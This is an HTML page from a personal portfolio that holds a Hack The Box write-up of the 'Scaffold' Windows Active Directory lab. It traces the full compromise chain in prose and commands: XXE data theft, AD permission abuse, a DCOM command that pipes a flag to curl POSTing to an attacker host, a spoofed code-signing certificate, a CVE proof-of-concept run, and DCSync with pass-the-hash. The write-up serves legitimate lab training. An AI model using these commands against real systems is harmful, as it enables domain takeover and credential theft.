@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>HTB — Scaffold — Charnyl Adaro</title>
+    <meta name="description" content="Hack The Box Scaffold writeup by Charnyl Adaro — Hard, Windows / AD. Sanitized full-box walkthrough." />
+    <meta property="og:type" content="article" />
+    <meta property="og:title" content="HTB — Scaffold — HTB Writeup" />
+    <meta property="og:description" content="Scaffold — Hard Windows / AD. Full sanitized walkthrough." />
+    <meta property="og:url" content="https://charnyladaro.github.io/portfolio/writeups/scaffold.html" />
+    <meta property="og:image" content="https://charnyladaro.github.io/portfolio/assets/profile-pic.png" />
+    <link rel="icon" type="image/png" href="../assets/cha-logo.png" />
+    <link rel="stylesheet" href="../style.css" />
+    <link rel="stylesheet" href="../assets/pygments.css" />
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" />
+</head>
+<body>
+    <a href="#main" class="skip-link">Skip to content</a>
+
+    <nav class="navbar" aria-label="Main navigation">
+        <div class="container nav-inner">
+            <a href="../index.html" class="logo" aria-label="Charnyl Adaro — home">
+                <span class="logo-mark">&gt;_</span>
+                <span class="logo-name">charnyl<span class="logo-dim">.adaro</span></span>
+            </a>
+            <ul class="nav-links" id="navLinks">
+                <li><a href="../index.html#about" class="nav-link">about</a></li>
+                <li><a href="../index.html#skills" class="nav-link">skills</a></li>
+                <li><a href="../index.html#experience" class="nav-link">experience</a></li>
+                <li><a href="../writeups.html" class="nav-link active">writeups</a></li>
+                <li><a href="../index.html#certifications" class="nav-link">certs</a></li>
+                <li><a href="../index.html#contact" class="nav-link">contact</a></li>
+                <li><a href="../index.html#contact" class="nav-cta">hire me</a></li>
+            </ul>
+            <button class="hamburger" id="hamburger" type="button" aria-label="Toggle navigation menu" aria-expanded="false" aria-controls="navLinks">
+                <span></span>
+                <span></span>
+                <span></span>
+            </button>
+        </div>
+    </nav>
+
+    <main id="main">
+        <header class="writeup-hero">
+            <div class="container">
+                <div class="breadcrumb">
+                    <a href="../index.html">~</a><span>/</span><a href="../writeups.html">writeups</a><span>/</span>scaffold
+                </div>
+                <div class="writeup-meta">
+                    <span class="badge badge--hard">Hard</span>
+                    <span class="badge badge--os">Windows / AD</span>
+                    <span class="badge">Windows / AD</span>
+                    <span class="sep">·</span>
+                    <span class="meta-item"><i class="far fa-calendar"></i> 25 Oct 2026</span>
+                    <span class="sep">·</span>
+                    <span class="meta-item"><i class="fas fa-flag-checkered"></i> user + root</span>
+                </div>
+                <h1>HTB — Scaffold</h1>
+                <div class="wc-tags"><span class="tag">LDAP</span><span class="tag">XXE</span><span class="tag">ADCS ESC1</span><span class="tag">Certighost</span><span class="tag">DCSync</span></div>
+
+                <div class="chain-box">
+                    <div class="chain-label">attack chain</div>
+                    <p>LDAP description leak → MDT Monitor stored XXE → AD ACL chain → ESC1 via a computer account → Certighost → DC impersonation → DCSync → root.</p>
+                </div>
+
+                <div class="notice">
+                    <i class="fas fa-triangle-exclamation"></i>
+                    <div>
+                        <strong>Sanitized + spoiler warning.</strong>
+                        Every flag, password, hash, token, and key in this writeup has been redacted.
+                        These machines may still be active on Hack The Box — if you are currently
+                        working on one, close this page and come back after you've owned it.
+                    </div>
+                </div>
+            </div>
+        </header>
+
+        <div class="container writeup-layout">
+            <aside class="writeup-aside">
+                <div class="toc-sticky">
+                    <details class="toc-box" open>
+                        <summary>// on_this_page</summary>
+                        <div class="toc">
+<ul>
+<li><a href="#1-recon">1. Recon</a></li>
+<li><a href="#2-foothold-ldap-leaks-mdt-monitor-xxe">2. Foothold: LDAP leaks + MDT Monitor XXE</a></li>
+<li><a href="#3-ad-acl-chain-to-a-user-shell">3. AD ACL chain to a user shell</a></li>
+<li><a href="#4-packaging-pipeline-certs-esc1-signed-msi-portal">4. Packaging pipeline: certs, ESC1, signed MSI, portal</a></li>
+<li><a href="#5-root-certighost-cve-2026-54121-dc-impersonation-dcsync">5. ROOT — Certighost (CVE-2026-54121) → DC impersonation → DCSync</a></li>
+<li><a href="#6-lessons-learned">6. Lessons learned</a></li>
+</ul>
+</div>
+
+                    </details>
+                    <p class="aside-note">
+                        source: Hack The Box lab · authorized testing only<br />
+                        flags + credentials redacted
+                    </p>
+                </div>
+            </aside>
+
+            <article class="prose">
+                <p><strong>Status:</strong> ✅ Fully owned (user + root).
+<strong>Flags:</strong>
+- <code>user.txt</code> = <code>HTB{user_flag_redacted}</code>
+- <code>root.txt</code> = <code>HTB{root_flag_redacted}</code></p>
+<p><strong>One-line chain:</strong> SSRF-free hire → LDAP description leak → MDT Monitor stored XXE → svc_deploy creds → AD ACL chain (AddSelf / groupType abuse) → DCOM user shell → code-signing certs (ESC1 via computer account) → signed MSI in the portal → <strong>Certighost (CVE-2026-54121) → DC impersonation → DCSync → root</strong>.</p>
+<hr />
+<h2 id="1-recon">1. Recon</h2>
+<ul>
+<li>DC <code>dc.scaffold.htb</code> (SCAFFOLD.HTB), Windows Server 2022.</li>
+<li>Ports: 53/80/88/135/139/389/443/445/464/593/636/3268/3269/5985/9389/<strong>9800/9801</strong> (MDT Monitor), 52951 (MSSQL SQLEXPRESS), high RPC.</li>
+<li>Starter creds (machine description): <strong><code>j.harris : [REDACTED]</code></strong></li>
+<li>No lockout (<code>lockoutThreshold = 0</code>).</li>
+</ul>
+<h2 id="2-foothold-ldap-leaks-mdt-monitor-xxe">2. Foothold: LDAP leaks + MDT Monitor XXE</h2>
+<ol>
+<li><strong>LDAP (as j.harris)</strong>: m.carter's <code>description</code> leaked <code>Temp reset: [REDACTED]</code> (account disabled + quarantined).</li>
+<li><strong>Ports 9800/9801 = Microsoft Deployment Toolkit Monitor</strong> (WCF event API + OData data API):
+   - <code>GET /MDTMonitorEvent/PostEvent?...</code> registers a deployment (anonymous!), <code>GET /MDTMonitorData/Computers</code> gives IDs.
+   - <code>MERGE /MDTMonitorData/Computers(&lt;id&gt;)</code> writes <code>Settings</code>; <code>GET /MDTMonitorEvent/GetSettings?uniqueID=…</code> <strong>parses it with .NET XmlDocument (pre-4.5.2) → OOB XXE as <code>svc_mdtmonitor</code></strong> (service runs as that account).
+   - DTD-based exfil: <code>&lt;!ENTITY % file SYSTEM "file:///&lt;path&gt;"&gt;</code> + <code>%eval;%exfil;</code> posting to our listener.</li>
+<li><strong>Stolen from <code>Y:\DeploymentShare\Control</code></strong>:
+   - <code>CustomSettings.ini</code> → <strong><code>svc_deploy : [REDACTED]</code></strong> (UserPassword field has the stale <code>[REDACTED]</code>)
+   - <code>Bootstrap.ini</code> → <code>svc_mdt : [REDACTED]</code> (stale)</li>
+</ol>
+<h2 id="3-ad-acl-chain-to-a-user-shell">3. AD ACL chain to a user shell</h2>
+<ul>
+<li><strong>Credential reuse</strong>: <code>r.wilson : [REDACTED]</code> (same as svc_deploy — "spray the leaked password").</li>
+<li>Edges (BloodHound/dacledit):</li>
+<li><code>r.wilson —AddSelf→ Helpdesk operator</code>; Helpdesk operator —WriteProperties→ <strong>m.carter</strong>.</li>
+<li><code>Identity_Operations (svc_deploy) —WriteProperty groupType→ IT</code>; <code>IT —AddSelf→ Endpoint Remote Management</code>.</li>
+<li>Steps (order matters — <strong>re-bind after group changes</strong>: LDAP evaluates ACLs against the bind-time token!):
+  1. r.wilson joins <code>Helpdesk operator</code>; <strong>new bind</strong> → enable m.carter (<code>userAccountControl = 66048</code>).
+  2. Quarantine bypass: the domain-root GPO sets <code>SeDenyNetworkLogonRight = Quarantined_Accounts</code> (m.carter ∈ it).
+     svc_deploy can write the group's <strong>groupType</strong> → flip security → <strong>distribution</strong> (0x80000008 → 8):
+     the SID leaves members' tokens, so the deny no longer applies. (Also verified: m.carter got <code>0x569 LOGON_TYPE_NOT_GRANTED</code> before the flip.)
+  3. svc_deploy flips <code>IT</code> → security-enabled (<code>-2147483646</code>), then m.carter (<code>IT</code> member) AddSelf → <code>Endpoint Remote Management</code>.</li>
+<li><strong>user.txt</strong> via DCOM <strong>MMC20.Application</strong> as m.carter (default LaunchPermission = Everyone; the ERM group is what the box story expects):
+  <code>dcomexec.py -nooutput -object MMC20 'scaffold.htb/m.carter:[REDACTED]@DC' \
+    'cmd /Q /c type C:\Users\m.carter\Desktop\user.txt | curl.exe -s -X POST --data-binary @- http://ATTACKER/out'</code>
+  Output capture notes: <code>-nooutput</code> is mandatory for non-admins (default path wraps in <code>1&gt; \\127.0.0.1\C$…</code> which fails), and exfil via <code>curl.exe</code> POST works great.</li>
+</ul>
+<h2 id="4-packaging-pipeline-certs-esc1-signed-msi-portal">4. Packaging pipeline: certs, ESC1, signed MSI, portal</h2>
+<ul>
+<li><strong><code>C:\Dev\DevCerts\InternalCodeSigning_0{1,2}.pfx</code></strong> (readable as m.carter) → cracked with rockyou: password <strong><code>[CERT_PASSWORD_REDACTED]</code></strong> → certs for <strong>d.cooper</strong> and <strong>t.walker</strong> (Client Auth + Code Signing EKUs).</li>
+<li><strong>d.cooper PKINIT</strong> (faketime +7h for clock skew) → NT hash <code>[NT_HASH_REDACTED]</code>; d.cooper = <code>Package_Developers</code> (portal uploader) + Remote Management Users.</li>
+<li><strong>Portal</strong> <code>portal.scaffold.htb</code> ("Scaffold MSI Portal", source at <code>C:\Dev\Build\ScaffoldPortal</code>):</li>
+<li>Roles: Developers=<code>Package_Developers</code>, Validators=<code>Package_Validators</code>, Admins=<code>Deployment_Admins</code>.</li>
+<li><strong>TrustedCert rule</strong>: MSI must be signed with <strong>Subject ⊇ "CN=Package_Developers"</strong> and <strong>Issuer ⊇ "scaffold-DC-CA"</strong> — "trusts the signature without asking who it was issued to".</li>
+<li>Workflow: Upload (Dev) → Approve (Validator) → Queue (Admin) → <strong>Deploy-Engine.ps1 (SYSTEM)</strong> verifies metadata vs <code>RepositoryApps</code> (ProductCode list) then installs.</li>
+<li><strong>ESC1 via a computer account</strong>: d.cooper has <strong>CreateChild on <code>OU=Dev_Machines</code></strong> → created <strong><code>DEVNODE31$</code></strong> → enrolled the <strong><code>PackagingCodeSigning</code></strong> template (EnrolleeSuppliesSubject, enroll = Domain Computers) with <strong>subject <code>CN=Package_Developers</code></strong> → <code>devnode31.pfx</code> (Code Signing EKU).</li>
+<li>Built a payload MSI (msitools <code>msibuild</code>; CustomAction <code>cmd.exe /c …</code> reading <code>Administrator\Desktop\root.txt</code> + POSTing it) and <strong>Authenticode-signed it</strong> with <code>devnode31.pfx</code> (osslsigncode). Uploaded via the portal as d.cooper (package #9 — Signed ✓, hash ✓, subject CN=Package_Developers ✓).</li>
+</ul>
+<h2 id="5-root-certighost-cve-2026-54121-dc-impersonation-dcsync">5. ROOT — Certighost (CVE-2026-54121) → DC impersonation → DCSync</h2>
+<p>The portal approval step needs a Validator/Admin identity — skipping it entirely: <strong>Certighost</strong>.</p>
+<ul>
+<li><strong>CVE-2026-54121</strong> = ADCS "chase" fallback abuse: a cert request may include <code>cdc</code> (client-DC host) + <code>rmd</code> (remote domain) attributes; the unpatched CA dials the attacker-named host for directory lookups and <strong>issues a certificate carrying the chosen identity — e.g., the DC's</strong>.</li>
+<li>Requires a computer account (the chase only fires for computer principals) — we had <code>DEVNODE31$</code>.</li>
+<li>PoC <code>aniqfakhrul/CVE-2026-54121</code> (rogue LDAP:389 + rogue SMB/LSA:445 on the attacker; needs root locally):
+  <code>sudo env LD_PRELOAD=libfaketime.so.1 FAKETIME="+7h" python3 certighost.py \
+    -d scaffold.htb -u svc_deploy -p '[REDACTED]' --dc-ip 10.129.246.248 \
+    --listener &lt;tun0-ip&gt; --ca scaffold-DC-CA --template Machine \
+    --computer-name 'DEVNODE31$' --computer-pass 'DevNode#2026!' --target-san 'DC$'</code>
+  → <code>CR_DISP_ISSUED</code> → <code>dc.pfx</code> (cert for <strong>DC$</strong>) → PKINIT → <code>dc.ccache</code> + <strong>DC$ NT hash <code>[NT_HASH_REDACTED]</code></strong>.</li>
+<li><strong>DCSync</strong> (NTLM PTH — Kerberos SMB fails on IP hosts, no <code>CIFS/&lt;ip&gt;</code> SPN):
+  <code>secretsdump.py -hashes :[NT_HASH_REDACTED] -just-dc-ntlm 'scaffold.htb/DC$@10.129.246.248'
+  → Administrator: [NT_HASH_REDACTED]</code></li>
+<li><code>wmiexec.py -hashes :[NT_HASH_REDACTED] Administrator@10.129.246.248</code> → <strong><code>root.txt</code> = <code>HTB{root_flag_redacted}</code></strong> 🏁</li>
+</ul>
+<h2 id="6-lessons-learned">6. Lessons learned</h2>
+<ol>
+<li><strong>LDAP ACLs use the token from bind time</strong> — after AddSelf/group changes, reconnect before the next write.</li>
+<li><strong>groupType abuse works both ways</strong>: flipping a group to security-enabled grants its ACEs; flipping a <em>quarantine</em> group to distribution silently disables every denial that referenced it (incl. GPO user-rights).</li>
+<li><strong>dcomexec <code>-nooutput</code></strong> for non-admin DCOM exec; capture output with <code>curl.exe</code> to a listener.</li>
+<li>Clock skew is real: carry <code>libfaketime</code> (+7h here) for every Kerberos step; NTLM PTH avoids SPN/DNS issues entirely.</li>
+<li><strong>"Trusted publisher" checks that only string-match Subject/Issuer are bypassable with an ESC1-spoofed code-signing cert</strong> (subject can be set to anything the requirement expects).</li>
+<li>When the intended workflow dead-ends (validator role unobtainable), the box's own CVE class (Certighost) collapses the whole domain — always check ADCS patch state (July 2026 updates missing here).</li>
+</ol>
+<hr />
+<p><em>Artifacts: <code>~/htb/10.129.246.248/</code> — <code>exploits/</code> (certighost.py, build_msi.sh, mdt_sweep.py, upload_msi.py, winrm_pth.py) and <code>loot/</code> (flags, domain hashes, creds ledger, certs, signed MSI, BloodHound + LDAP dumps).</em></p>
+
+                <div class="writeup-footer-nav">
+                    
+                <a href="cohort.html" class="wp-nav-link prev">
+                    <span class="wp-dir">&larr; previous writeup</span>
+                    <span class="wp-name">HTB — Cohort</span>
+                </a>
+                    
+                <a href="blocksynergy.html" class="wp-nav-link next">
+                    <span class="wp-dir">next writeup &rarr;</span>
+                    <span class="wp-name">HTB — BlockSynergy</span>
+                </a>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container footer-inner">
+            <div class="footer-left">
+                &copy; <span id="year">2026</span> <strong>Charnyl Adaro</strong> · built with intent, no frameworks.
+            </div>
+            <div class="footer-socials">
+                <a href="https://linkedin.com/in/charnyladaro" target="_blank" rel="noopener noreferrer" aria-label="LinkedIn"><i class="fab fa-linkedin"></i></a>
+                <a href="https://github.com/charnyladaro" target="_blank" rel="noopener noreferrer" aria-label="GitHub"><i class="fab fa-github"></i></a>
+                <a href="mailto:charnyladaro@gmail.com" aria-label="Email"><i class="fas fa-envelope"></i></a>
+            </div>
+        </div>
+    </footer>
+
+    <script src="../script.js"></script>
+</body>
+</html>
